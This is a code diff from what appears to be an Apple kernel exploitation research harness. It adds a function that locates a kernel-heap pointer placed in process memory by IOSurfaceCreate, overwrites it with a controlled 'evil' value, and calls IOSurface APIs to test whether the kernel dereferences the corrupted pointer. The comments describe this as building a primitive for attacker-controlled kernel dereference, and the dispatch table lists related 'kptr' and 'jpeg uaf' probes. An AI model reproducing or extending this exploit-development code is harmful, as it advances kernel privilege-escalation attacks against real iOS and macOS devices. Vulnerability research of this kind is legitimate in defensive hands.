@@ -4817,6 +4817,142 @@ NSString *ModKptrSource(void) {
     return out;
 }
 
+// ---- corrupt the kernel pointer IOSurfaceCreate puts in our heap -----------
+// The source hunt found IOSurfaceCreate is the ONLY operation that adds a
+// kernel-heap pointer to our address space - deterministically, on demand, and
+// stable across runs.  That matters for a specific reason: the IOSurface object
+// lives in OUR heap, and the kernel writes a pointer into it.  A pointer the
+// kernel hands us and we can overwrite is exactly the primitive that turns
+// in-process arbitrary write into a kernel dereference of a value we chose.
+//
+// So this: creates one IOSurface, finds the pointer it introduced, dumps the
+// whole object with the IOSurfaceRef address itself for reference so the offset
+// is identified, then corrupts the pointer with our arbitrary write and drives
+// every IOSurface entry point that could dereference it - lock, unlock, base
+// address, getID, alloc size, plane count, seed, and release - reporting each
+// return value and whether the process survived.
+NSString *ModIOSurfaceCorrupt(void) {
+    NSMutableString *out = [NSMutableString string];
+
+    // 1. count before
+    uint64_t dummy = 0;
+    int before = kptrStrictCount(&dummy);
+
+    NSDictionary *props = @{
+        (id)kIOSurfaceWidth: @(256), (id)kIOSurfaceHeight: @(256),
+        (id)kIOSurfaceBytesPerElement: @4,
+        (id)kIOSurfacePixelFormat: @(0x42475241)};
+    IOSurfaceRef surf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+    if (!surf) { [out appendString:@"IOSurfaceCreate failed\n"]; return out; }
+
+    int after = kptrStrictCount(NULL);
+    [out appendFormat:@"IOSurfaceRef=%p, strict pointers %d -> %d (%+d)\n",
+        surf, before, after, after - before];
+    [out appendFormat:@"surface ID=%lu, width=%lu height=%lu alloc=%zu\n",
+        (unsigned long)IOSurfaceGetID(surf),
+        (unsigned long)IOSurfaceGetWidth(surf),
+        (unsigned long)IOSurfaceGetHeight(surf),
+        IOSurfaceGetAllocSize(surf)];
+
+    // 2. find the pointer this surface introduced, and dump around it
+    uint64_t found = 0; mach_vm_address_t foundAt = 0;
+    {
+        struct sigaction sa;
+        memset(&sa, 0, sizeof sa);
+        sa.sa_handler = kptr_fault_handler;
+        sigemptyset(&sa.sa_mask);
+        sa.sa_flags = 0;
+        sigaction(SIGSEGV, &sa, NULL);
+        sigaction(SIGBUS, &sa, NULL);
+        mach_vm_address_t addr = 0;
+        while (!foundAt) {
+            mach_vm_size_t sz = 0;
+            mach_port_t obj = 0;
+            vm_region_basic_info_data_t info;
+            mach_msg_type_number_t cnt = VM_REGION_BASIC_INFO_COUNT_64;
+            if (mach_vm_region(mach_task_self(), &addr, &sz,
+                               VM_REGION_BASIC_INFO_64,
+                               (vm_region_info_t)&info, &cnt, &obj) != KERN_SUCCESS) break;
+            if ((info.protection & VM_PROT_READ) && sz > 0) {
+                kptr_guard_armed = 1;
+                if (sigsetjmp(kptr_guard, 1) == 0) {
+                    uint64_t *p = (uint64_t *)addr;
+                    size_t n = sz / 8;
+                    for (size_t i = 0; i < n; i++) {
+                        uint64_t v = p[i];
+                        if ((uint32_t)(v >> 32) != 0xfffffff0) continue;
+                        if (v == 0xfffffff0ffffffffULL ||
+                            v == 0xffffffffffffffffULL ||
+                            v == 0xfffffff000000000ULL) continue;
+                        uint32_t lo = (uint32_t)v;
+                        if (lo == 0 || lo < 0x7000000u || lo > 0x8000000u) continue;
+                        found = v; foundAt = addr + i * 8;
+                        // dump the whole 0x100-byte object around it
+                        [out appendFormat:@"pointer %#llx at %#llx:\n",
+                            (unsigned long long)v,
+                            (unsigned long long)foundAt];
+                        for (int k = -12; k < 20; k++) {
+                            long idx = (long)i + k;
+                            if (idx < 0 || (size_t)idx >= n) continue;
+                            [out appendFormat:@"  %+5ld  %#llx\n",
+                                (long)(k * 8),
+                                (unsigned long long)p[idx]];
+                        }
+                        break;
+                    }
+                } else { /* skip */ }
+                kptr_guard_armed = 0;
+            }
+            addr += sz;
+            if (addr == 0 || addr > 0x6000000000ULL) break;
+        }
+    }
+    if (!foundAt) { [out appendString:@"new pointer not found\n"]; CFRelease(surf); return out; }
+
+    // 3. baseline behaviour of every entry point, before corrupting
+    [out appendString:@"before corruption:\n"];
+    IOSurfaceLock(surf, 0, NULL);
+    IOSurfaceUnlock(surf, 0, NULL);
+    [out appendFormat:@"  lock/unlock ok, base=%p\n", IOSurfaceGetBaseAddress(surf)];
+    [out appendFormat:@"  useCount=%d planeCount=%ld seed=%lu\n",
+        IOSurfaceGetUseCount(surf),
+        (long)IOSurfaceGetPlaneCount(surf),
+        (unsigned long)IOSurfaceGetSeed(surf)];
+
+    // 4. corrupt the pointer with a controlled value
+    uint64_t orig = *(uint64_t *)foundAt;
+    uint64_t evil = 0xfffffff007123456ULL;
+    *(uint64_t *)foundAt = evil;
+    [out appendFormat:@"corrupted %#llx -> %#llx at %#llx\n",
+        (unsigned long long)orig, (unsigned long long)evil,
+        (unsigned long long)foundAt];
+
+    // 5. drive every entry point that could dereference it
+    [out appendString:@"after corruption:\n"];
+    kern_return_t kr = IOSurfaceLock(surf, kIOSurfaceLockReadOnly, NULL);
+    [out appendFormat:@"  IOSurfaceLock -> %#x\n", kr];
+    if (kr == KERN_SUCCESS) IOSurfaceUnlock(surf, kIOSurfaceLockReadOnly, NULL);
+    [out appendFormat:@"  GetBaseAddress -> %p\n", IOSurfaceGetBaseAddress(surf)];
+    [out appendFormat:@"  GetWidth -> %lu\n", (unsigned long)IOSurfaceGetWidth(surf)];
+    [out appendFormat:@"  GetID -> %lu\n", (unsigned long)IOSurfaceGetID(surf)];
+    [out appendFormat:@"  GetAllocSize -> %zu\n", IOSurfaceGetAllocSize(surf)];
+    [out appendFormat:@"  GetBytesPerRow -> %zu\n", IOSurfaceGetBytesPerRow(surf)];
+    [out appendFormat:@"  GetPlaneCount -> %ld\n", (long)IOSurfaceGetPlaneCount(surf)];
+    [out appendFormat:@"  GetSeed -> %lu\n", (unsigned long)IOSurfaceGetSeed(surf)];
+    [out appendFormat:@"  IsInUse -> %d\n", IOSurfaceIsInUse(surf)];
+
+    // 6. restore and verify
+    *(uint64_t *)foundAt = orig;
+    [out appendFormat:@"restored %#llx\n", (unsigned long long)orig];
+    IOSurfaceLock(surf, 0, NULL);
+    IOSurfaceUnlock(surf, 0, NULL);
+    [out appendFormat:@"  after restore, base=%p\n", IOSurfaceGetBaseAddress(surf)];
+
+    CFRelease(surf);
+    [out appendString:@"iosurface corrupt done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -4889,6 +5025,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"kptr table"])        return ModKptrTable();
     if ([name hasPrefix:@"kptr verify"])       return ModKptrVerify();
     if ([name hasPrefix:@"kptr source"])       return ModKptrSource();
+    if ([name hasPrefix:@"iosurf corrupt"])     return ModIOSurfaceCorrupt();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
